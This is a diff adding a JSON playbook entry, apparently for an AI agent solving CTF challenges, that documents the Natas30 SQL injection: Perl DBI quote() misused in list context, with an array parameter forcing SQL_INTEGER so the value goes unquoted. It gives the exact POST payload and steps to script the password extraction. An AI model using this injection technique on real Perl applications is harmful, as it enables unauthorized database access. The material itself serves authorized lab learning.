@@ -1,0 +1,32 @@
+{
+  "id": "web-natas30-quote-list-injection",
+  "category": "web-sql",
+  "title": "Natas30：Perl DBI quote() 列表 + SQL_INTEGER 不加引号，SQL 注入读 natas31",
+  "tags": [
+    "web",
+    "natas",
+    "perl",
+    "DBI",
+    "quote",
+    "SQL注入",
+    "SQL_INTEGER",
+    "数组"
+  ],
+  "triggers": [
+    "natas30",
+    "DBI",
+    "quote",
+    "index-source"
+  ],
+  "skill": "sql-injection",
+  "budget": 2,
+  "playbook": [
+    "源码：`$query=\"Select * FROM users where username =\".$dbh->quote(param('username')).\" and password =\".$dbh->quote(param('password'))`",
+    "Perl 陷阱：`param('password')` 在列表上下文返回一个列表；若 password 传数组，`$dbh->quote($value, $type)` 把第二个元素当 SQL 类型，`SQL_INTEGER=4` 时返回**不加引号**的值",
+    "POST `username=natas31&password[]=\"sqli\" or 1&password[]=4`，password 变成未加引号的 `\"sqli\" or 1` -> `(username='natas31' and password=\"sqli\") or 1` 恒真",
+    "响应 `win! here is your result: natas31<口令>`；在**一个 run_python 脚本**里 POST（password 传数组），正则取 32 位口令"
+  ],
+  "lesson": "natas30 误用 Perl DBI->quote：传数组使 quote($v, SQL_INTEGER) 返回不加引号的值，从而 SQL 注入读 natas31 口令。",
+  "applicability": "授权 CTF/Natas 中 Perl DBI quote() 在列表上下文被误用、可传数组控制 SQL 类型的题。",
+  "status": "curated"
+}
